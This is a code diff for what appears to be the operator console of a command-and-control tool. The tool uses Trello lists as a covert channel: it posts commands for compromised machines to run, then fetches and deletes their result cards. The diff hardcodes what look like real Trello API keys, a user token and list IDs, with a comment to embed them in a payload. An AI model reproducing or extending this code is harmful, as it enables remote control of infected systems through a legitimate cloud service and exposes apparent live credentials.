@@ -5,16 +5,30 @@
 #include <thread>
 #include <chrono>
 
-const std::string API_KEY  = "YOUR_API_KEY";
-const std::string TOKEN    = "YOUR_TOKEN";
-const std::string COMMANDS_LIST_ID = "YOUR_COMMANDS_LIST_ID";
-const std::string RESULTS_LIST_ID  = "YOUR_RESULTS_LIST_ID";
+// --- Configuration (embed these in your payload) ---
+
+// API_KEY: this identifies your Trello application
+const std::string API_KEY  = "a2375382ce03d69998c5f008cea2d7fa";
+// TOKEN: this is your Trello user token, which allows access to your boards and lists
+const std::string TOKEN    = "ATTA2fca34e54d2c1c8c415d35b806fd182c0ac1f2b5f92e555c4f0c53b3df5c75e4B1BBAEDA";
+// BOARD_ID: this is the ID of the board where you want to manage cards
+const std::string BOARD_ID = "sIW51uJ8";
+// COMMANDS_LIST_ID: this is the ID of the list where you will post commands
+const std::string COMMANDS_LIST_ID = "6a6ca4a36f0fdda9c3e26595";
+// RESULTS_LIST_ID: this is the ID of the list where you will fetch results
+const std::string RESULTS_LIST_ID  = "6a6cb0d238443b157e6481cc";
 
 std::wstring BuildPath(const std::string& endpoint) {
-    std::string full = endpoint + "?key=" + API_KEY + "&token=" + TOKEN;
+    std::string full = endpoint;
+    if (full.find('?') != std::string::npos)
+        full += "&key=" + API_KEY + "&token=" + TOKEN;
+    else
+        full += "?key=" + API_KEY + "&token=" + TOKEN;
     return std::wstring(full.begin(), full.end());
 }
 
+// Post a command to the Trello list for execution.
+// trello.com/1/cards?key=<API_KEY>&token=<TOKEN>&idList=<COMMANDS_LIST_ID>&name=<command>
 void PostCommand(const std::string& command) {
     std::string fullQuery = "?key=" + API_KEY + "&token=" + TOKEN +
                             "&idList=" + COMMANDS_LIST_ID +
@@ -24,6 +38,8 @@ void PostCommand(const std::string& command) {
     std::cout << "[+] Command posted.\n";
 }
 
+// Fetch results from the Trello list and display them, then delete the result cards.
+// trello.com/1/lists/<RESULTS_LIST_ID>/cards?filter=open
 void FetchResults() {
     std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
     std::wstring wListPath = BuildPath(listPath);
